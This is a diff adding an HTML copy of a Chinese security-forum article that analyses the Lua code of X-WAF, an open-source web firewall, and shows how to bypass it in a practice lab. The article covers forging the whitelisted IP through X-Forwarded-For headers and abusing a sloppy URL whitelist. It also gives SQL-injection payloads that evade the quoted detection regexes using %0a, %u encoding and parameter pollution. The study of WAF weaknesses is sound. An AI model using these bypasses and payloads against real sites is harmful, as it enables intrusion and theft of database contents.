@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>X-WAF：一款适合练手的云WAF</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>X-WAF：一款适合练手的云WAF</h1>
+
+<div class="meta">
+
+作者：Bypass
+
+<br>
+
+发布时间：2018-04-16 13:54:21
+
+<br>
+
+浏览：8901
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">X-WAF：一款适合练手的云WAF</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-04-16 13:54:21</span>
+<span class="meta_comments"><a href="articles-45302.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-12068.html" title="Bypass" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Bypass</a></span>
+                        <span class="meta_eyes">8901</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<strong>0x00 前言</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">​X-WAF是一款适用中、小企业的云WAF系统，让中、小企业也可以非常方便地拥有自己的免费云WAF。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">本文从代码出发，一步步理解WAF的工作原理，多姿势进行WAF Bypass。</p><br>
+<strong>0x01 环境搭建</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">官网：<a href="https://www.t00ls.com/" target="_blank">https://waf.xsec.io</a><br>
+</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">github源码：<a href="https://github.com/xsec-lab/x-waf" target="_blank">https://github.com/xsec-lab/x-waf</a></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">X-WAF下载安装后，设置反向代理访问构造的SQL注入点</p><br>
+<strong>0x02 代码分析</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">首先看一下整体的目录结构，</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">nginx_conf 目录为参考配置（可删除），rules目录存放过滤规则</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">init.lua 加载规则，access.lua 程序启动，config.lua 配置文件</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">主要逻辑实现全部在util.lua和waf.lua文件。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/18041613524c74f3c38036a096.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/18041613524c74f3c38036a096.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">代码逻辑很简单，先熟悉一下检测流程，程序入口在waf.lua 第262-274行中：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code0"><pre><code>-- waf start<br>
+function _M.check()<br>
+&nbsp; &nbsp; if _M.white_ip_check() then<br>
+&nbsp; &nbsp; elseif _M.black_ip_check() then<br>
+&nbsp; &nbsp; elseif _M.user_agent_attack_check() then<br>
+&nbsp; &nbsp; elseif _M.white_url_check() then<br>
+&nbsp; &nbsp; elseif _M.url_attack_check() then<br>
+&nbsp; &nbsp; elseif _M.cc_attack_check() then<br>
+&nbsp; &nbsp; elseif _M.cookie_attack_check() then<br>
+&nbsp; &nbsp; elseif _M.url_args_attack_check() then<br>
+&nbsp; &nbsp; elseif _M.post_attack_check() then<br>
+&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return<br>
+&nbsp; &nbsp; end</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">这个一个多条件判断语句，一旦满足前面的条件就不再进行后面的检测。</p><strong>白名单</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">首先判断IP白名单，我们来看一下white_ip_check()函数，同文件下的第50-64行：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code1"><pre><code>-- white ip check<br>
+function _M.white_ip_check()<br>
+&nbsp; &nbsp; if config.config_white_ip_check == "on" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;local IP_WHITE_RULE = _M.get_rule('whiteip.rule')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;local WHITE_IP = util.get_client_ip()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if IP_WHITE_RULE ~= nil then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for _, rule in pairs(IP_WHITE_RULE) do<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if rule ~= "" and rulematch(WHITE_IP, rule, "jo") then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;util.log_record(config.config_log_dir, 'White_IP', ngx.var_request_uri, "", "")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return true<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end<br>
+&nbsp; &nbsp; end<br>
+end</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">默认配置IP白名单是开启状态，读取IP白名单规则与获取的客户端IP进行比对，我们再来跟进看一下get_client_ip()函数，在util.lua文件中，第83-96行：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code2"><pre><code>-- Get the client IP<br>
+function _M.get_client_ip()<br>
+&nbsp; &nbsp; local CLIENT_IP = ngx.req.get_headers()["X_real_ip"]<br>
+&nbsp; &nbsp; if CLIENT_IP == nil then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CLIENT_IP = ngx.req.get_headers()["X_Forwarded_For"]<br>
+&nbsp; &nbsp; end<br>
+&nbsp; &nbsp; if CLIENT_IP == nil then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CLIENT_IP = ngx.var.remote_addr<br>
+&nbsp; &nbsp; end<br>
+&nbsp; &nbsp; if CLIENT_IP == nil then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CLIENT_IP = ""<br>
+&nbsp; &nbsp; end<br>
+&nbsp; &nbsp; return CLIENT_IP<br>
+end</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">在这段获取客户端IP的代码中，获取的X_real_ip、X_Forwarded_For是用户可控的，存在客户端IP地址可伪造的风险。最后再来看一下，rules目录中whiteip.rule的默认配置：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code3"><pre><code>[{"Id":74,"RuleType":"whiteip","RuleItem":"8.8.8.8"}]</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">IP白名单规则默认IP：8.8.8.8 为白名单</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">因此我们可以通过构造HTTP请求Header实现伪造IP来源为 8.8.8.8 ，从而绕过x-waf的所有安全防御。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>Bypass 测试</strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">先来一张拦截效果图</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/18041613525a8dcec35a9561ff.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/18041613525a8dcec35a9561ff.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: center;"><font face="monospace "><img src="https://www.t00ls.com/file://C:\Users\Aaron\Desktop\%E5%8E%9F%E5%88%9B%E6%96%87%E7%AB%A0\X-waf\2.png?lastModify=1523857718" onload="thumbImg(this)" alt=""></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">伪造客户端IP绕过：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/18041613521a49b3316c134ace.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/18041613521a49b3316c134ace.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: center;"><font face="monospace "><img src="https://www.t00ls.com/file://C:\Users\Aaron\Desktop\%E5%8E%9F%E5%88%9B%E6%96%87%E7%AB%A0\X-waf\3.png?lastModify=1523857718" onload="thumbImg(this)" alt=""></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">另外有趣的是，在blackip.rule里面，把8.8.8.8放置在黑名单里面，但这并没有什么用，IP白名单已经跳出多条件判断，不会再进行IP黑名单检测。CC攻击的防御也主要是从客户端获取IP，也可以伪造客户端IP轻易绕过限制。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code4"><pre><code>[{"Id":2,"RuleType":"blackip","RuleItem":"8.8.8.8"},{"Id":3,"RuleType":"blackip","RuleItem":"1.1.1.1"}]</code></pre></div><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">同样来看一下url白名单white_url_check()函数：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code5"><pre><code>function _M.white_url_check()<br>
+&nbsp; &nbsp; if config.config_white_url_check == "on" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;local URL_WHITE_RULES = _M.get_rule('writeurl.rule')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;local REQ_URI = ngx.var.request_uri<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if URL_WHITE_RULES ~= nil then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for _, rule in pairs(URL_WHITE_RULES) do<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if rule ~= "" and rulematch(REQ_URI, rule, "joi") then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return true<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end<br>
+&nbsp; &nbsp; end<br>
+end</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">添加了一下URL白名单功能，感觉无效，对比了一下rules文件，可以发现加载的rule文件名不一致。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">这里应该是作者的一个笔误，writeurl.rule和whiteUrl.rule。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/180416135379b2daba5a902b73.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/180416135379b2daba5a902b73.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: center;"><font face="monospace "><img src="https://www.t00ls.com/file://C:\Users\Aaron\Desktop\%E5%8E%9F%E5%88%9B%E6%96%87%E7%AB%A0\X-waf\4.png?lastModify=1523857718" onload="thumbImg(this)" alt=""></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">默认url白名单配置：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code6"><pre><code>[{"Id":73,"RuleType":"whiteUrl","RuleItem":"/news/"}]</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">另外，这里使用ngx.re.find进行ngx.var.request_uri和rule匹配，只要url中存在/news/，就不进行检测，绕过安全防御规则。比如 : /test/sql,php/news/?id=1、/test/sql,php?id=1&amp;b=/news/ 等形式可绕过。</p><br>
+<strong>正则匹配</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">接下来，我们主要来看一下M.url_args_attack_check()、M.post_attack_check()：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code7"><pre><code>-- deny url args<br>
+function _M.url_args_attack_check()<br>
+&nbsp; &nbsp; if config.config_url_args_check == "on" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;local ARGS_RULES = _M.get_rule('args.rule')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for _, rule in pairs(ARGS_RULES) do<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;local REQ_ARGS = ngx.req.get_uri_args()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for key, val in pairs(REQ_ARGS) do<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; local ARGS_DATA = {}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if type(val) == 'table' then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ARGS_DATA = table.concat(val, " ")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ARGS_DATA = val<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ARGS_DATA and type(ARGS_DATA) ~= "boolean" and rule ~= "" and rulematch(unescape(ARGS_DATA), rule, "joi") then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;util.log_record(config.config_log_dir, 'Get_Attack', ngx.var.request_uri, "-", rule)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if config.config_waf_enable == "on" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;util.waf_output()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return true<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end<br>
+&nbsp; &nbsp; end<br>
+&nbsp; &nbsp; return false<br>
+end</code></pre></div><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code8"><pre><code>-- deny post<br>
+function _M.post_attack_check()<br>
+&nbsp; &nbsp; if config.config_post_check == "on" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ngx.req.read_body()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;local POST_RULES = _M.get_rule('post.rule')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for _, rule in pairs(POST_RULES) do<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;local POST_ARGS = ngx.req.get_post_args() or {}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for k, v in pairs(POST_ARGS) do<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; local post_data = ""<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if type(v) == "table" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;post_data = table.concat(v, ", ")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; elseif type(v) == "boolean" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;post_data = k<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;post_data = v<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if rule ~= "" and rulematch(post_data, rule, "joi") then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;util.log_record(config.config_log_dir, 'Post_Attack', post_data, "-", rule)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if config.config_waf_enable == "on" then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;util.waf_output()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return true<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;end<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end<br>
+&nbsp; &nbsp; end<br>
+&nbsp; &nbsp; return false<br>
+end</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">两段函数在一定程度上是类似的，使用ngx.req.get_uri_args、ngx.req.get_post_args 获取数据来源，前者来自 uri 请求参数，而后者来自 post 请求内容，并未对数据进行特殊处理，然后都使用rulematch(data, rule, "joi")来进行匹配。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">rule中比较关键SQL注入防御规则如下：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code9"><pre><code>select.+(from|limit)<br>
+(?:(union(.*?)select))<br>
+(?:from\W+information_schema\W)</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>绕过姿势一：%0a</strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">由于使用的是joi来修饰，我们可以用%0a来进行绕过。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code10"><pre><code>/sql.php?id=1 union%0aselect 1,schema_name,3%0afrom /!12345information_schema.schemata/ </code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804161353dd550edbc181cfeb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804161353dd550edbc181cfeb.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: center;"><font face="monospace "><img src="https://www.t00ls.com/file://C:\Users\Aaron\Desktop\%E5%8E%9F%E5%88%9B%E6%96%87%E7%AB%A0\X-waf\5.png?lastModify=1523857718" onload="thumbImg(this)" alt=""></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>绕过姿势二：%u特性</strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">主要利用IIS服务器支持unicode的解析</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code11"><pre><code>/sql.aspx?id=1 union selec%u0054 null,table_name,null fro%u004d information_schema.tables</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804161353a569e5616f16b8bd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804161353a569e5616f16b8bd.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: center;"><font face="monospace "><img src="https://www.t00ls.com/file://C:\Users\Aaron\Desktop\%E5%8E%9F%E5%88%9B%E6%96%87%E7%AB%A0\X-waf\6.png?lastModify=1523857718" onload="thumbImg(this)" alt=""></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>绕过姿势三：HPP+GPC</strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">使用GPC三种方式可以进行参数传递,利用apsx特性，将获取到参数拼接起来，可成功Bypass</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code12"><pre><code>/sql.aspx?id=1 union/*POST:Id=2*/select null,system_user,null</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804161353570939f5876ee77f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804161353570939f5876ee77f.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: center;"><font face="monospace "><img src="https://www.t00ls.com/file://C:\Users\Aaron\Desktop\%E5%8E%9F%E5%88%9B%E6%96%87%E7%AB%A0\X-waf\7.png?lastModify=1523857718" onload="thumbImg(this)" alt=""></font></p><br>
+<strong>0x03 总结</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">​ 这是一款适合用来进行WAF Bypass练手的云WAF，通过代码层面熟悉WAF的工作原理，进一步理解和应用各种服务器特性、数据库特性来进行尝试Bypass，期待与你来交流更多姿势。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">自评TCV:1<br>
+</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12068.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Bypass</span></a><span class="posts">26篇文章</span><span class="posts">415篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">一个网络安全爱好者，对技术有着偏执狂一样的追求。<br>
+<br>
+欢迎关注个人微信公众号：Bypass--</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
